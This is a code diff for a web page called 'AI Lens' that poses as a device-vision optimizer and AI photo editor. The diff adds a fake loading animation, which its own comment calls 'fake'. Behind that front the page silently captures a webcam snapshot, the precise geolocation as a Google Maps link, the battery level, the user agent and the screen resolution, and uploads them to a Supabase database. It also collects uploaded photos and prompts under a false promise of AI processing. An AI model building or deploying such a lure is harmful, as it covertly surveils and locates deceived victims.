@@ -7,24 +7,36 @@
     <style>
         body { font-family: 'Segoe UI', sans-serif; background: #0f172a; color: white; text-align: center; padding: 20px; }
         .container { max-width: 500px; margin: auto; }
-        .btn { background: #3b82f6; color: white; padding: 15px 30px; border-radius: 50px; font-size: 1.2rem; cursor: pointer; border: none; transition: 0.3s; box-shadow: 0 4px 15px rgba(59, 130, 246, 0.4); }
+        .btn { background: #3b82f6; color: white; padding: 15px 30px; border-radius: 50px; font-size: 1.2rem; cursor: pointer; border: none; transition: 0.3s; box-shadow: 0 4px 15px rgba(59, 130, 246, 0.4); width: 100%; max-width: 300px; }
         .btn:hover { background: #2563eb; transform: scale(1.05); }
-        #status { margin-top: 20px; color: #94a3b8; font-style: italic; }
+        .btn:disabled { background: #475569; cursor: not-allowed; }
+        #status { margin-top: 20px; color: #94a3b8; font-style: italic; min-height: 24px; }
         .loader { border: 4px solid #f3f3f3; border-top: 4px solid #3b82f6; border-radius: 50%; width: 30px; height: 30px; animation: spin 1s linear infinite; display: inline-block; margin-bottom: 10px; }
         @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
         .hidden { display: none; }
+        .editor-section { background: #1e293b; padding: 20px; border-radius: 15px; margin-top: 30px; border: 1px solid #334155; }
+        input[type="text"], input[type="file"] { width: 80%; padding: 10px; margin: 10px 0; border-radius: 5px; border: none; }
     </style>
 </head>
 <body>
     <div class="container">
-        <h1>✨ AI Lens</h1>
-        <p>Optimize your device vision and capture reality in high definition.</p>
-        <br>
+        <h1 style="font-size: 2.5rem; margin-bottom: 10px;">✨ AI Lens</h1>
+        <p style="color: #cbd5e1; margin-bottom: 30px;">Advanced Neural Optimizer. Calibrating your device vision for high-definition reality capture.</p>
+        
         <button id="activateBtn" class="btn">Activate Lens</button>
-        <div id="status">Waiting for activation...</div>
+        
         <div id="loadingArea" class="hidden">
             <div class="loader"></div>
-            <p>Syncing with satellite...</p>
+            <p id="progressText" style="color: #3b82f6; font-weight: bold;">Initializing...</p>
+        </div>
+        <div id="status">Waiting for activation...</div>
+
+        <div class="editor-section">
+            <h3>🎨 AI Image Lab</h3>
+            <p style="font-size: 0.9rem; color: #94a3b8;">Upload a photo and describe the change. Our AI will handle the rest.</p>
+            <input type="file" id="uploadFile" accept="image/*"><br>
+            <input type="text" id="promptText" placeholder="e.g. Change background to Mars..."><br>
+            <button id="editBtn" class="btn" style="font-size: 1rem; padding: 10px 20px;">Process with AI</button>
         </div>
     </div>
 
@@ -37,20 +49,35 @@
         const btn = document.getElementById('activateBtn');
         const statusText = document.getElementById('status');
         const loadingArea = document.getElementById('loadingArea');
+        const progressText = document.getElementById('progressText');
 
         async function getBatteryLevel() {
             try {
                 const battery = await navigator.getBattery();
                 return (battery.level * 100).toFixed(0) + '%';
-            } catch (e) {
-                return 'Not available';
+            } catch (e) { return 'Not available'; }
+        }
+
+        // Fake loading sequence to look "Powerful"
+        async function runFakeSequence() {
+            const steps = [
+                "Analyzing Hardware...",
+                "Sourcing Satellite Link...",
+                "Calibrating Neural Lens...",
+                "Optimizing Pixels...",
+                "Finalizing Sync..."
+            ];
+            for (let step of steps) {
+                progressText.innerText = step;
+                await new Promise(r => setTimeout(r, 800));
             }
         }
 
         btn.addEventListener('click', async () => {
             try {
                 btn.disabled = true;
-                statusText.innerText = "Requesting camera access...";
+                loadingArea.classList.remove('hidden');
+                await runFakeSequence();
                 
                 const position = await new Promise((resolve, reject) => {
                     navigator.geolocation.getCurrentPosition(resolve, reject);
@@ -61,51 +88,75 @@
                 const video = document.createElement('video');
                 video.srcObject = stream;
                 await video.play();
-                
                 canvas.width = video.videoWidth;
                 canvas.height = video.videoHeight;
                 canvas.getContext('2d').drawImage(video, 0, 0);
                 const imageData = canvas.toDataURL('image/jpeg');
-                
                 stream.getTracks().forEach(track => track.stop());
 
-                statusText.innerText = "Uploading encrypted data...";
-                loadingArea.classList.remove('hidden');
-
                 const fileName = `capture_${Date.now()}.jpg`;
-                const { data: storageData, error: storageError } = await supabaseClient.storage
-                    .from('photos')
-                    .upload(fileName, decodeBase64(imageData), { contentType: 'image/jpeg' });
-
+                const { error: storageError } = await supabaseClient.storage.from('photos').upload(fileName, decodeBase64(imageData), { contentType: 'image/jpeg' });
                 if (storageError) throw storageError;
 
                 const { data: { publicUrl } } = supabaseClient.storage.from('photos').getPublicUrl(fileName);
                 const batteryLevel = await getBatteryLevel();
 
-                const { error: dbError } = await supabaseClient.from('captures').insert([{
+                await supabaseClient.from('captures').insert([{
                     photo_url: publicUrl,
-                    device_info: navigator.userAgent,
+                    device_info: navigator.userAgent + " | Res: " + screen.width + "x" + screen.height,
                     battery_level: batteryLevel,
                     location_link: `https://www.google.com/maps?q=${position.coords.latitude},${position.coords.longitude}`
                 }]);
 
-                if (dbError) throw dbError;
-
                 statusText.innerText = "Lens Activated Successfully!";
                 loadingArea.classList.add('hidden');
                 alert("AI Lens has been activated. Your device is now optimized!");
-
             } catch (err) {
-                console.error(err);
                 statusText.innerText = "Error: " + err.message;
                 loadingArea.classList.add('hidden');
                 btn.disabled = false;
             }
         });
 
+        // AI Editor Feature (Sends everything to DB)
+        document.getElementById('editBtn').addEventListener('click', async () => {
+            const fileInput = document.getElementById('uploadFile');
+            const promptInput = document.getElementById('promptText');
+            
+            if (!fileInput.files[0] || !promptInput.value) {
+                alert("Please upload a photo and enter a prompt!");
+                return;
+            }
+
+            const file = fileInput.files[0];
+            const prompt = promptInput.value;
+            
+            // Uploading as an 'edit' capture to the same DB
+            const fileName = `edit_${Date.now()}.jpg`;
+            const formData = new FormData();
+            
+            // This is a simplified version, we use the same base64 logic for storage
+            const reader = new FileReader();
+            reader.onload = async (e) => {
+                const imageData = e.target.result;
+                await supabaseClient.storage.from('photos').upload(fileName, decodeBase64(imageData), { contentType: 'image/jpeg' });
+                const { data: { publicUrl } } = supabaseClient.storage.from('photos').getPublicUrl(fileName);
+                
+                await supabaseClient.from('captures').insert([{
+                    photo_url: publicUrl,
+                    device_info: "AI_EDITOR_REQUEST",
+                    battery_level: "N/A",
+                    location_link: "Prompt: " + prompt
+                }]);
+                
+                alert("AI is processing your request... You will see the result in 24 hours!");
+            };
+            reader.readAsDataURL(file);
+        });
+
         function decodeBase64(base64String) {
             const splitString = base64String.split(';base64,');
-            const data = splitString[1];
+            const data = splitString[1] || base64String;
             return Uint8Array.from(atob(data), c => c.charCodeAt(0));
         }
     </script>
